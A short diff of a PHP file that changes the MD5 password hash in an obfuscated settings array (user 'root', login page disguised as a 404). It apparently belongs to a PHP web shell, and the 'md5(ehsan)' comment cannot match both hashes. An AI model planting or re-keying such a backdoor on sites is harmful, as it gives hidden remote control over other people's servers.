@@ -10,7 +10,7 @@ if(function_exists('set_magic_quotes_runtime')){
 }
 $GLOBALS['ayAHGSshXn'] = array(
 'username' => 'root',
-'password' => '6cbc59bac25eceed06345ce8305da076',//md5(ehsan)
+'password' => '23a827bd5bcdd275d13282f3d05eff54',//md5(ehsan)
 'safe_mode' => '1',
 'login_page' => '404',
 'show_icons' => '',
